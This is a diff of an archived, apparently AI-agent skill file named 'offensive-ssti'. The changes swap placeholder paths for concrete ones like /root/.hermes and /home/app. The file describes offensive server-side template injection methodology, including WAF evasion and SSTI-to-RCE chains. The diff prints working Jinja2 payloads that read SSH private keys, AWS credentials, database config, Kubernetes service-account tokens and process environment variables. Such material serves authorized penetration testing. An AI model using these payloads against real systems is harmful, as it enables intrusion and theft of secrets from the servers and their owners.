@@ -1,11 +1,11 @@
-<!-- archived from <DSH_HOME>/skills/security/offensive-ssti/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/offensive-ssti/SKILL.md on 2026-10-21 -->
 
 ---
 name: offensive-ssti
 description: "Dense description covering Server-Side Template Injection across Jinja2, Twig, Freemarker, Velocity, Pebble, Smarty, Mako, Handlebars, ERB, Thymeleaf, EJS, Pug. Engine fingerprinting, filter bypass, blind exploitation, WAF evasion, SSTI-to-RCE chains. Tools: tplmap. CWE-1336. MITRE T1190. Use when testing template rendering endpoints or exploiting template injection for code execution."
 ---
 
-> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-ssti`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-ssti/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-ssti`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-ssti/…')`，不要相对 `references/legacy/` 解析。
 
 # Server-Side Template Injection (SSTI) -- Offensive Methodology
 
@@ -501,8 +501,8 @@ with `T(java.lang.Thread).sleep(5000)` in preprocessing wrapper.
 ```python
 {{''.__class__.__mro__[1].__subclasses__()[40]('app.py').read()}}                               # Source code
 {{''.__class__.__mro__[1].__subclasses__()[40]('/var/www/config/database.yml').read()}}          # DB creds
-{{''.__class__.__mro__[1].__subclasses__()[40]('<WORKDIR>/.ssh/id_rsa').read()}}                 # SSH keys
-{{''.__class__.__mro__[1].__subclasses__()[40]('<WORKDIR>/.aws/credentials').read()}}            # AWS creds
+{{''.__class__.__mro__[1].__subclasses__()[40]('/home/app/.ssh/id_rsa').read()}}                 # SSH keys
+{{''.__class__.__mro__[1].__subclasses__()[40]('/home/app/.aws/credentials').read()}}            # AWS creds
 {{''.__class__.__mro__[1].__subclasses__()[40]('/var/run/secrets/kubernetes.io/serviceaccount/token').read()}}  # K8s token
 {{''.__class__.__mro__[1].__subclasses__()[40]('/proc/self/environ').read()}}                    # Process env
 ```
